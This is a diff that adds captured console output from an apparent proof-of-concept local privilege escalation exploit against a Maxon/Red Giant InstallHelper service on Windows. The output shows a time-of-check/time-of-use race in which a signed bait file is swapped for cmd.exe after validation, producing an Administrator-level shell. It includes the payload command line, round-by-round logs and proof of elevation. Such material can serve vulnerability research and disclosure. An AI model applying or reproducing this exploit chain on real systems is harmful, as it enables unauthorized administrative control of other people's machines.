@@ -1,0 +1,48 @@
+CinemaCoup - captured PoC console output
+Host: Windows 11 x64, Maxon App 2026.1 / Red Giant 2026.1
+Run: 2026-12-12, round 1
+
+NOTE: this capture is from the run that proved the chain. It predates two
+cosmetic fixes now in CinemaCoup.py:
+  * the outer wrapper uses /C instead of /K, so the stage.exe window exits and
+    releases the service worker immediately;
+  * success detection reads MainWindowTitle instead of WMI CommandLine, because
+    WMI redacts CommandLine for the higher-integrity child.
+The elevation proof itself is unchanged and independently verified below.
+
+==============================================================================
+ OPERATION ZEROPOINT - InstallHelper TOCTOU -> elevated cmd PoC
+==============================================================================
+[*] service pid: 4416
+[*] checkpermissions: status=0 err=None body=b'{\n\t"status" : true\n}'
+  [bait] C:\Program Files\Maxon\Services\InstallHelper.exe -> Valid|Maxon Computer GmbH
+[*] payload cmd line: C:\Users\aiden\AppData\Local\Temp\zp_lpe\stage.exe /K mkdir "C:\Users\aiden\AppData\Local\Temp\zp_lpe\win.lock" 2>nul && start "" cmd /K "C:\Users\aiden\AppData\Local\Temp\zp_lpe\zp_inner.bat" || exit
+
+--- round 1/3 ---
+[*] staged signed bait at C:\Users\aiden\AppData\Local\Temp\zp_lpe\stage.exe
+[*] before swap: verified/enqueued=6 rejected403=0 replied=11
+[*] swapped validated file -> cmd.exe: True
+[*] after swap: verified/enqueued=7 rejected403=9 elapsed=8.36s
+[+] elevated shell spawned. proof=C:\Users\aiden\AppData\Local\Temp\zp_lpe\proof2.txt
+    Mandatory Label\High Mandatory Level                          Label            S-1-16-12288
+    BUILTIN\Administrators                                        Alias            S-1-5-32-544
+[!] detached cmd not found (proof exists; shell may have exited)
+[*] restored signed bait at stage: True
+
+Follow-up process inspection (independent of the PoC detector):
+
+Id               : 28592
+ProcessName      : cmd
+SessionId        : 3
+StartTime        : 12/12/2026 8:59:24 AM
+MainWindowHandle : 3278776
+MainWindowTitle  : Administrator:  ZEROPOINT-ELEVATED
+
+ProcessId       : 28592
+ParentProcessId : 26028
+Name            : cmd.exe
+SessionId       : 3
+
+taskkill /PID 28592
+  ERROR: The process with PID 28592 could not be terminated.
+  Reason: Access is denied.
